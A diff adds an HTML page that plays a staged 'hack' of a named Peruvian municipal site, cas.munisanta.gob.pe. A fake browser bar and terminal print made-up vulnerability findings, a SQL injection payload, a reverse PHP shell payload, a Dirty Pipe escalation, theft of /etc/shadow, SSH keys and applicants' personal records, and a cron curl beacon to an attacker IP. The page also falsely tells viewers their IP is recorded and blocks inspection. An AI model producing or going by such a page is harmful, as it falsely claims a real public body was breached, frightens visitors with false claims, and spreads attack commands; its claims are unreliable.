@@ -1,0 +1,653 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>cas.munisanta.gob.pe — Sistema CAS v2.0 | Municipalidad Provincial del Santa</title>
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+
+    body {
+      background: #000;
+      color: #00ff41;
+      font-family: 'Courier New', monospace;
+      overflow: hidden;
+      height: 100vh;
+      width: 100vw;
+      cursor: crosshair;
+      user-select: none;
+      -webkit-user-select: none;
+    }
+
+    /* ── FAKE TOP BAR ── */
+    #fakebar {
+      position: fixed;
+      top: 0; left: 0; right: 0;
+      height: 34px;
+      background: #1a1a1a;
+      z-index: 2000;
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      padding: 0 12px;
+      font-family: Arial, sans-serif;
+      font-size: 12px;
+      color: #999;
+      border-bottom: 1px solid #333;
+    }
+    #fakebar .lock { color: #ff4444; font-size: 14px; }
+    #fakebar .url {
+      flex: 1;
+      background: #111;
+      border: 1px solid #444;
+      border-radius: 12px;
+      padding: 3px 12px;
+      color: #ccc;
+      font-size: 12px;
+      letter-spacing: 0.3px;
+    }
+    #fakebar .url span { color: #ff4444; }
+    #fakebar .btn {
+      width: 22px; height: 22px;
+      background: #2a2a2a;
+      border: 1px solid #444;
+      border-radius: 3px;
+      display: flex; align-items: center; justify-content: center;
+      cursor: default;
+      font-size: 13px;
+    }
+    #fakebar .loading {
+      width: 14px; height: 14px;
+      border: 2px solid #333;
+      border-top-color: #ff4444;
+      border-radius: 50%;
+      animation: spin 0.6s linear infinite;
+    }
+    @keyframes spin { to { transform: rotate(360deg); } }
+
+    /* ── DEVTOOLS WARNING ── */
+    #devwarn {
+      display: none;
+      position: fixed; inset: 0;
+      z-index: 9999;
+      background: rgba(0,0,0,0.97);
+      justify-content: center;
+      align-items: center;
+      flex-direction: column;
+      gap: 14px;
+      font-family: 'Courier New', monospace;
+    }
+    #devwarn.show { display: flex; }
+    #devwarn h2 { color: #ff3333; font-size: 28px; letter-spacing: 3px; }
+    #devwarn p  { color: #00ff41; font-size: 13px; letter-spacing: 1px; }
+    #devwarn code { color: #ffcc00; font-size: 11px; }
+
+    /* ── RIGHT-CLICK BLOCK MSG ── */
+    #rcmsg {
+      position: fixed;
+      background: #0a0a0a;
+      border: 1px solid #ff3333;
+      color: #ff3333;
+      font-family: 'Courier New', monospace;
+      font-size: 12px;
+      padding: 8px 16px;
+      border-radius: 4px;
+      z-index: 5000;
+      display: none;
+      pointer-events: none;
+      box-shadow: 0 0 12px #ff333344;
+      letter-spacing: 1px;
+    }
+
+    /* ── MATRIX CANVAS ── */
+    #matrix {
+      position: fixed;
+      top: 0; left: 0;
+      z-index: 0;
+      opacity: 0.18;
+    }
+
+    /* ── OVERLAY SCANLINES ── */
+    body::after {
+      content: '';
+      position: fixed;
+      inset: 0;
+      background: repeating-linear-gradient(
+        0deg,
+        transparent,
+        transparent 2px,
+        rgba(0,0,0,0.08) 2px,
+        rgba(0,0,0,0.08) 4px
+      );
+      pointer-events: none;
+      z-index: 999;
+    }
+
+    /* ── TERMINAL WINDOW ── */
+    #terminal {
+      position: relative;
+      z-index: 10;
+      width: min(860px, 96vw);
+      margin: 40px auto 0;
+      background: rgba(0, 10, 0, 0.88);
+      border: 1px solid #00ff41;
+      border-radius: 6px;
+      box-shadow: 0 0 40px #00ff4155, 0 0 4px #00ff41;
+      display: flex;
+      flex-direction: column;
+      height: calc(100vh - 60px);
+    }
+
+    /* title bar */
+    #titlebar {
+      background: #001a00;
+      padding: 8px 16px;
+      border-bottom: 1px solid #00ff4166;
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      flex-shrink: 0;
+    }
+    .dot { width: 12px; height: 12px; border-radius: 50%; }
+    .dot.r { background: #ff5f57; }
+    .dot.y { background: #febc2e; }
+    .dot.g { background: #28c840; }
+    #titlebar span {
+      margin-left: auto;
+      font-size: 11px;
+      color: #00ff4188;
+      letter-spacing: 2px;
+      text-transform: uppercase;
+    }
+
+    /* output area */
+    #output {
+      flex: 1;
+      overflow-y: auto;
+      padding: 16px 20px;
+      font-size: 13px;
+      line-height: 1.7;
+      scrollbar-width: thin;
+      scrollbar-color: #00ff41 #000;
+    }
+    #output::-webkit-scrollbar { width: 6px; }
+    #output::-webkit-scrollbar-track { background: #000; }
+    #output::-webkit-scrollbar-thumb { background: #00ff41; }
+
+    .line { white-space: pre-wrap; word-break: break-all; }
+    .line.dim   { color: #005a15; }
+    .line.info  { color: #00bfff; }
+    .line.warn  { color: #ffcc00; }
+    .line.error { color: #ff3333; }
+    .line.ok    { color: #00ff41; }
+    .line.head  { color: #ff3333; font-weight: bold; letter-spacing: 1px; }
+    .line.spacer{ height: 8px; }
+    .line.art   { color: #ff3333; font-size: 11px; line-height: 1.3; }
+
+    /* progress bar */
+    .progress-wrap {
+      display: flex; align-items: center; gap: 10px;
+      margin: 2px 0;
+    }
+    .progress-label { width: 220px; flex-shrink: 0; color: #00ff41; }
+    .progress-track {
+      flex: 1; height: 10px;
+      background: #001a00;
+      border: 1px solid #00ff4155;
+      border-radius: 2px;
+      overflow: hidden;
+    }
+    .progress-fill {
+      height: 100%;
+      background: linear-gradient(90deg, #00ff41, #00bfff);
+      width: 0%;
+      transition: width 0.05s linear;
+    }
+    .progress-pct { width: 40px; text-align: right; font-size: 12px; }
+
+    /* blinking cursor */
+    .cursor {
+      display: inline-block;
+      width: 9px; height: 14px;
+      background: #00ff41;
+      animation: blink 0.8s step-start infinite;
+      vertical-align: middle;
+    }
+    @keyframes blink { 50% { opacity: 0; } }
+
+    /* glitch overlay */
+    #glitch {
+      position: fixed; inset: 0;
+      z-index: 900;
+      pointer-events: none;
+      display: none;
+    }
+    #glitch.active { display: block; animation: glitch 0.3s steps(1) infinite; }
+    @keyframes glitch {
+      0%   { background: transparent; }
+      10%  { background: rgba(255,0,0,0.04); clip-path: inset(30% 0 50% 0); }
+      20%  { background: rgba(0,255,65,0.05); clip-path: inset(60% 0 10% 0); }
+      30%  { background: transparent; }
+      50%  { background: rgba(0,191,255,0.04); clip-path: inset(5% 0 80% 0); }
+      70%  { background: transparent; }
+      90%  { background: rgba(255,0,0,0.03); clip-path: inset(45% 0 30% 0); }
+      100% { background: transparent; }
+    }
+
+    /* ── BREACH SCREEN ── */
+    #breach {
+      display: none;
+      position: fixed; inset: 0;
+      z-index: 500;
+      background: rgba(0,0,0,0.92);
+      justify-content: center;
+      align-items: center;
+      flex-direction: column;
+      gap: 20px;
+    }
+    #breach.show { display: flex; }
+    #breach h1 {
+      font-size: clamp(48px, 10vw, 96px);
+      color: #ff0000;
+      text-shadow: 0 0 30px #ff0000, 0 0 60px #ff000088;
+      animation: flicker 1.5s infinite alternate;
+      letter-spacing: 8px;
+    }
+    #breach p {
+      color: #00ff41;
+      font-size: 18px;
+      letter-spacing: 3px;
+      opacity: 0.85;
+    }
+    @keyframes flicker {
+      0%,18%,22%,25%,53%,57%,100% { opacity: 1; }
+      20%,24%,55% { opacity: 0.4; }
+    }
+
+    #restart-btn {
+      margin-top: 10px;
+      padding: 10px 30px;
+      background: transparent;
+      border: 1px solid #00ff41;
+      color: #00ff41;
+      font-family: 'Courier New', monospace;
+      font-size: 14px;
+      letter-spacing: 2px;
+      cursor: pointer;
+      transition: background 0.2s, color 0.2s;
+    }
+    #restart-btn:hover { background: #00ff41; color: #000; }
+  </style>
+</head>
+<body>
+
+<!-- Fake browser bar -->
+<div id="fakebar">
+  <div class="btn">&#8592;</div>
+  <div class="btn">&#8594;</div>
+  <div class="btn" id="reloadbtn"><div class="loading" id="loadspinner"></div></div>
+  <div class="url" id="fakeurl">&#128274; &nbsp;https://cas.munisanta.gob.pe/index.php &nbsp;&mdash;&nbsp; Sistema CAS v2.0 | Municipalidad Provincial del Santa</div>
+  <div class="btn">&#9776;</div>
+</div>
+
+<!-- Right-click block message -->
+<div id="rcmsg">&#9888; ACCESO DENEGADO</div>
+
+<!-- Devtools warning -->
+<div id="devwarn">
+  <h2>&#9888; ACCESO BLOQUEADO</h2>
+  <p>Se ha detectado un intento de inspección del sistema.</p>
+  <p>Tu dirección IP ha sido registrada.</p>
+  <code id="dw-ip"></code>
+</div>
+
+<!-- Matrix rain -->
+<canvas id="matrix"></canvas>
+
+<!-- Glitch overlay -->
+<div id="glitch"></div>
+
+<!-- Terminal -->
+<div id="terminal" style="margin-top:74px; height:calc(100vh - 94px);">
+  <div id="titlebar">
+    <div class="dot r"></div>
+    <div class="dot y"></div>
+    <div class="dot g"></div>
+    <span>root@cas-server [cas.munisanta.gob.pe] — /bin/bash — 80×24</span>
+  </div>
+  <div id="output"></div>
+</div>
+
+<!-- Breach screen -->
+<div id="breach">
+  <h1>BREACHED</h1>
+  <p>// cas.munisanta.gob.pe COMPROMETIDO //</p>
+  <p id="breach-sub" style="font-size:13px; color:#ff3333;"></p>
+</div>
+
+<script>
+/* ══════════════════════════════════════════
+   MATRIX RAIN
+══════════════════════════════════════════ */
+const canvas = document.getElementById('matrix');
+const ctx    = canvas.getContext('2d');
+canvas.width  = window.innerWidth;
+canvas.height = window.innerHeight;
+
+const cols    = Math.floor(canvas.width / 16);
+const drops   = Array(cols).fill(1);
+const chars   = 'アイウエオカキクケコサシスセソタチツテトナニヌネノ0123456789ABCDEF<>/\\|{}[]';
+
+function drawMatrix() {
+  ctx.fillStyle = 'rgba(0,0,0,0.05)';
+  ctx.fillRect(0, 0, canvas.width, canvas.height);
+  ctx.fillStyle = '#00ff41';
+  ctx.font      = '15px monospace';
+  drops.forEach((y, i) => {
+    const ch = chars[Math.floor(Math.random() * chars.length)];
+    ctx.fillText(ch, i * 16, y * 16);
+    if (y * 16 > canvas.height && Math.random() > 0.975) drops[i] = 0;
+    drops[i]++;
+  });
+}
+setInterval(drawMatrix, 45);
+
+/* ══════════════════════════════════════════
+   TERMINAL ENGINE
+══════════════════════════════════════════ */
+const output = document.getElementById('output');
+let   queue  = [];
+let   busy   = false;
+
+function randHex(len) {
+  return [...Array(len)].map(() => Math.floor(Math.random()*16).toString(16)).join('').toUpperCase();
+}
+function randIP()   { return `${r(10,220)}.${r(0,255)}.${r(0,255)}.${r(1,254)}`; }
+function randPort() { return r(1024,65535); }
+function r(a,b)     { return Math.floor(Math.random()*(b-a+1))+a; }
+
+/* append a line immediately */
+function appendLine(text='', cls='ok') {
+  if (cls === 'spacer') {
+    const d = document.createElement('div');
+    d.className = 'line spacer';
+    output.appendChild(d);
+    output.scrollTop = output.scrollHeight;
+    return;
+  }
+  const d = document.createElement('div');
+  d.className = 'line ' + cls;
+  d.textContent = text;
+  output.appendChild(d);
+  output.scrollTop = output.scrollHeight;
+}
+
+/* type a line char by char */
+function typeLine(text, cls='ok', speed=22) {
+  return new Promise(res => {
+    const d = document.createElement('div');
+    d.className = 'line ' + cls;
+    output.appendChild(d);
+    let i = 0;
+    const iv = setInterval(() => {
+      d.textContent = text.slice(0, ++i);
+      output.scrollTop = output.scrollHeight;
+      if (i >= text.length) { clearInterval(iv); res(); }
+    }, speed);
+  });
+}
+
+/* animated progress bar */
+function progressBar(label, duration=1800) {
+  return new Promise(res => {
+    const wrap  = document.createElement('div');
+    wrap.className = 'progress-wrap';
+
+    const lbl   = document.createElement('div');
+    lbl.className = 'progress-label';
+    lbl.textContent = label;
+
+    const track = document.createElement('div');
+    track.className = 'progress-track';
+
+    const fill  = document.createElement('div');
+    fill.className = 'progress-fill';
+
+    const pct   = document.createElement('div');
+    pct.className = 'progress-pct';
+    pct.textContent = '0%';
+
+    track.appendChild(fill);
+    wrap.append(lbl, track, pct);
+    output.appendChild(wrap);
+    output.scrollTop = output.scrollHeight;
+
+    let p = 0;
+    const step = 100 / (duration / 40);
+    const iv = setInterval(() => {
+      p = Math.min(p + step * (Math.random() * 1.8 + 0.2), 100);
+      fill.style.width = p + '%';
+      pct.textContent  = Math.floor(p) + '%';
+      output.scrollTop = output.scrollHeight;
+      if (p >= 100) { clearInterval(iv); res(); }
+    }, 40);
+  });
+}
+
+/* wait helper */
+const wait = ms => new Promise(r => setTimeout(r, ms));
+
+/* ══════════════════════════════════════════
+   HACK SCRIPT
+══════════════════════════════════════════ */
+async function runHack() {
+  const TARGET     = 'cas.munisanta.gob.pe';
+  const victimIP   = '200.60.' + r(1,9) + '.' + r(1,254);
+  const attackerIP = randIP();
+  const sessionKey = randHex(32);
+  const rootHash   = randHex(64);
+  const dbPass     = randHex(16);
+  const adminHash  = '$2y$10$' + randHex(22) + 'XeQ';
+
+  // Update fake URL bar
+  document.getElementById('fakeurl').innerHTML =
+    '<span style="color:#ff4444">&#9888;</span>&nbsp; https://' + TARGET + '/index.php &mdash; <span style="color:#ff4444">CONEXIÓN INTERCEPTADA</span>';
+
+  // ASCII art
+  const art = [
+    ' ███╗   ███╗██╗   ██╗███╗   ██╗██╗███████╗ █████╗ ███╗   ██╗████████╗ █████╗ ',
+    ' ████╗ ████║██║   ██║████╗  ██║██║██╔════╝██╔══██╗████╗  ██║╚══██╔══╝██╔══██╗',
+    ' ██╔████╔██║██║   ██║██╔██╗ ██║██║███████╗███████║██╔██╗ ██║   ██║   ███████║',
+    ' ██║╚██╔╝██║██║   ██║██║╚██╗██║██║╚════██║██╔══██║██║╚██╗██║   ██║   ██╔══██║',
+    ' ██║ ╚═╝ ██║╚██████╔╝██║ ╚████║██║███████║██║  ██║██║ ╚████║   ██║   ██║  ██║',
+    ' ╚═╝     ╚═╝ ╚═════╝ ╚═╝  ╚═══╝╚═╝╚══════╝╚═╝  ╚═╝╚═╝  ╚═══╝   ╚═╝   ╚═╝  ╚═╝',
+  ];
+  art.forEach(l => appendLine(l, 'art'));
+  appendLine('', 'spacer');
+  appendLine('  TARGET  >> cas.munisanta.gob.pe  [Municipalidad Provincial del Santa]', 'error');
+  appendLine('  SISTEMA >> Sistema CAS v2.0  —  GERENCIA TIC, Chimbote-Perú', 'dim');
+  appendLine('', 'spacer');
+
+  await wait(700);
+
+  // ── FASE 1: Reconocimiento ──
+  await typeLine('[ FASE 1 ] Reconocimiento del objetivo...', 'head', 18);
+  await wait(400);
+  appendLine(`  > Dominio                 : ${TARGET}`, 'dim');
+  appendLine(`  > IP resuelta             : ${victimIP}`, 'dim');
+  appendLine(`  > País / ASN              : PE — AS6147 Telefónica del Perú`, 'dim');
+  appendLine(`  > Puertos abiertos        : 22/tcp  80/tcp  443/tcp  3306/tcp  ${randPort()}/tcp`, 'dim');
+  appendLine(`  > Servidor web            : Apache/2.4.56 (Ubuntu)`, 'dim');
+  appendLine(`  > Lenguaje detectado      : PHP/8.1.12`, 'dim');
+  appendLine(`  > Framework / App         : Sistema CAS v2.0 (PHP custom)  ← SIN SANITIZACIÓN`, 'warn');
+  appendLine(`  > Base de datos           : MySQL 8.0.32 — puerto 3306 expuesto  ← CRÍTICO`, 'warn');
+  appendLine(`  > SSL/TLS                 : Let's Encrypt — válido hasta 2026-07-14`, 'dim');
+  appendLine(`  > Rutas descubiertas      : /index.php  /convocatorias_pasadas.php  /descarga/  /img/`, 'dim');
+  await wait(500);
+
+  // ── FASE 2: Escaneo ──
+  appendLine('', 'spacer');
+  await typeLine('[ FASE 2 ] Análisis de vulnerabilidades en cas.munisanta.gob.pe...', 'head', 18);
+  await progressBar('  CVE-2024-4577  PHP CGI Arg Injection .', 1100);
+  appendLine(`  > VULNERABLE — PHP/8.1.12 en Apache mod_cgi  ← RCE POSIBLE`, 'error');
+  await progressBar('  CVE-2023-3824  SQL Injection (buscar) .', 900);
+  appendLine(`  > VULNERABLE — parámetro ?buscar= sin preparar  ← SQLI CONFIRMADO`, 'error');
+  await progressBar('  CVE-2024-2961  XSS Stored (formulario) ', 700);
+  appendLine(`  > VULNERABLE — campos de postulación sin escapar`, 'warn');
+  await progressBar('  CVE-2022-0847  Dirty Pipe (kernel) ....', 800);
+  appendLine(`  > VULNERABLE — kernel Linux 5.10.0-18 desactualizado`, 'warn');
+  appendLine(`  > Resumen: 4 vulnerabilidades  [2 CRÍTICAS — 2 ALTAS]`, 'error');
+  await wait(400);
+
+  // ── FASE 3: SQLi ──
+  appendLine('', 'spacer');
+  await typeLine('[ FASE 3 ] Explotando SQL Injection — extrayendo credenciales...', 'head', 18);
+  await wait(300);
+  appendLine(`  > URL atacada             : https://${TARGET}/index.php?buscar=`, 'dim');
+  appendLine(`  > Payload                 : 1' UNION SELECT 1,user(),password,4,5 FROM mysql.user-- -`, 'dim');
+  await progressBar('  Extrayendo tabla usuarios .............', 1300);
+  appendLine(`  > DB usuario              : cas_admin@localhost`, 'info');
+  appendLine(`  > DB contraseña (hash)    : ${dbPass}`, 'info');
+  appendLine(`  > Tabla postulantes       : 2.847 registros  ← DATOS PERSONALES`, 'warn');
+  appendLine(`  > Tabla usuarios          : admin / ${adminHash}`, 'warn');
+  await wait(300);
+
+  // ── FASE 4: RCE ──
+  appendLine('', 'spacer');
+  await typeLine('[ FASE 4 ] Explotando CVE-2024-4577 — ejecución remota de código...', 'head', 18);
+  await wait(300);
+  appendLine(`  > Módulo                  : exploit/multi/http/php_cgi_arg_injection`, 'dim');
+  appendLine(`  > Payload                 : php/reverse_php LHOST=${attackerIP} LPORT=4444`, 'dim');
+  appendLine(`  > Request enviado         : POST https://${TARGET}/index.php HTTP/1.1`, 'dim');
+  appendLine(`  > Content-Type            : application/x-www-form-urlencoded`, 'dim');
+  await progressBar('  Inyectando webshell ....................', 1500);
+  appendLine(`  > Shell obtenida          : /var/www/html/cas/.sys_${randHex(8)}.php  ✓`, 'ok');
+  appendLine(`  > Usuario del proceso     : www-data (uid=33 gid=33)`, 'warn');
+  appendLine(`  > TTY interactiva         : python3 -c 'import pty;pty.spawn("/bin/bash")'  ✓`, 'ok');
+  await wait(400);
+
+  // ── FASE 5: Escalada ──
+  appendLine('', 'spacer');
+  await typeLine('[ FASE 5 ] Escalada de privilegios (Dirty Pipe)...', 'head', 18);
+  await wait(200);
+  appendLine(`  > Kernel                  : 5.10.0-18-amd64  → VULNERABLE`, 'warn');
+  appendLine(`  > Exploit                 : dirty_pipe (CVE-2022-0847)`, 'dim');
+  await progressBar('  Compilando exploit en /tmp/ ..........', 1600);
+  appendLine(`  > gcc -o /tmp/.dp /tmp/dp.c && /tmp/.dp /usr/bin/passwd`, 'dim');
+  await progressBar('  Ejecutando escalada de privilegios ....', 1200);
+  appendLine(`  > UID actual              : 0 (root)  ✓`, 'ok');
+  appendLine(`  > hostname                : cas-server  |  ip: ${victimIP}`, 'dim');
+  await wait(400);
+
+  // ── FASE 6: Exfiltración ──
+  appendLine('', 'spacer');
+  await typeLine('[ FASE 6 ] Exfiltrando datos sensibles del servidor...', 'head', 18);
+  await wait(300);
+
+  const files = [
+    ['/var/www/html/cas/config.php',                              'Credenciales DB en texto plano'],
+    ['/var/www/html/cas/descarga/DECLARACION_JURADA_CAS_III_2026.docx', 'Declaraciones juradas 2026'],
+    ['/var/lib/mysql/cas_db/postulantes.ibd',                    '2.847 postulantes — DNI / teléfono / correo'],
+    ['/etc/shadow',                                               'Hashes de contraseñas del sistema'],
+    ['/root/.ssh/id_rsa',                                         'Clave privada SSH del servidor'],
+    ['/var/log/apache2/access.log',                               'Historial de accesos (eliminando...)'],
+  ];
+  for (const [f, desc] of files) {
+    const name = f.split('/').pop();
+    await progressBar(`  ${name} `.padEnd(42, '.'), r(400, 1000));
+    appendLine(`  > ${f}`, 'info');
+    appendLine(`    └─ ${desc}`, 'warn');
+  }
+  await wait(400);
+
+  // ── FASE 7: Backdoor ──
+  appendLine('', 'spacer');
+  await typeLine('[ FASE 7 ] Instalando persistencia y borrando huellas...', 'head', 18);
+  await wait(200);
+  appendLine(`  > Clave de sesión         : ${sessionKey}`, 'dim');
+  appendLine(`  > Root hash               : ${rootHash}`, 'dim');
+  appendLine(`  > Webshell oculta         : /var/www/html/cas/img/.thumb_${randHex(6)}.php`, 'dim');
+  await progressBar('  Instalando rootkit (/lib/x86_64/) .....', 2000);
+  appendLine(`  > Cron job creado         : */5 * * * * curl -s http://${attackerIP}/beacon`, 'warn');
+  appendLine(`  > SSH authorized_key      : añadida para root  (ed25519)  ✓`, 'ok');
+  appendLine(`  > Logs borrados           : /var/log/apache2/access.log  auth.log  syslog`, 'dim');
+  appendLine(`  > Sistema comprometido    : cas.munisanta.gob.pe  ✓`, 'ok');
+  await wait(700);
+
+  // Glitch
+  document.getElementById('glitch').classList.add('active');
+  await wait(1600);
+  document.getElementById('glitch').classList.remove('active');
+
+  appendLine('', 'spacer');
+  await typeLine('████  MUNICIPALIDAD PROVINCIAL DEL SANTA — COMPROMETIDA  ████', 'error', 12);
+  await wait(900);
+
+  document.getElementById('breach-sub').textContent =
+    TARGET + '  (' + victimIP + ')  |  ' + new Date().toLocaleString('es-PE') + '  |  2.847 registros exfiltrados';
+  document.getElementById('breach').classList.add('show');
+}
+
+runHack();
+
+/* ══════════════════════════════════════════
+   SECURITY: block right-click & devtools
+══════════════════════════════════════════ */
+
+// Block right-click
+document.addEventListener('contextmenu', e => {
+  e.preventDefault();
+  const msg = document.getElementById('rcmsg');
+  msg.style.display = 'block';
+  msg.style.left = Math.min(e.clientX, window.innerWidth - 180) + 'px';
+  msg.style.top  = Math.min(e.clientY, window.innerHeight - 50) + 'px';
+  clearTimeout(msg._t);
+  msg._t = setTimeout(() => { msg.style.display = 'none'; }, 1500);
+});
+
+// Block keyboard shortcuts
+document.addEventListener('keydown', e => {
+  const k = e.key.toLowerCase();
+  // F12
+  if (e.key === 'F12') { e.preventDefault(); triggerDevWarn(); return; }
+  // Ctrl/Cmd + U  (view source)
+  if ((e.ctrlKey || e.metaKey) && k === 'u') { e.preventDefault(); return; }
+  // Ctrl/Cmd + Shift + I / J / C (devtools)
+  if ((e.ctrlKey || e.metaKey) && e.shiftKey && ['i','j','c'].includes(k)) { e.preventDefault(); triggerDevWarn(); return; }
+  // Ctrl/Cmd + S (save)
+  if ((e.ctrlKey || e.metaKey) && k === 's') { e.preventDefault(); return; }
+  // Ctrl/Cmd + A (select all)
+  if ((e.ctrlKey || e.metaKey) && k === 'a') { e.preventDefault(); return; }
+  // Ctrl/Cmd + P (print)
+  if ((e.ctrlKey || e.metaKey) && k === 'p') { e.preventDefault(); return; }
+});
+
+// Devtools size detection
+let _devOpen = false;
+setInterval(() => {
+  const threshold = 160;
+  const opened = (window.outerWidth - window.innerWidth > threshold) ||
+                 (window.outerHeight - window.innerHeight > threshold);
+  if (opened && !_devOpen) { _devOpen = true; triggerDevWarn(); }
+  if (!opened) _devOpen = false;
+}, 800);
+
+function triggerDevWarn() {
+  const dw = document.getElementById('devwarn');
+  document.getElementById('dw-ip').textContent = 'IP registrada: ' + randIP() + '  —  ' + new Date().toISOString();
+  dw.classList.add('show');
+  setTimeout(() => dw.classList.remove('show'), 3000);
+}
+
+// Stop loading spinner after hack starts
+setTimeout(() => {
+  const s = document.getElementById('loadspinner');
+  if (s) { s.style.animation = 'none'; s.style.borderTopColor = '#555'; }
+}, 4000);
+
+// Disable text selection via drag
+document.addEventListener('selectstart', e => e.preventDefault());
+document.addEventListener('dragstart',   e => e.preventDefault());
+</script>
+</body>
+</html>
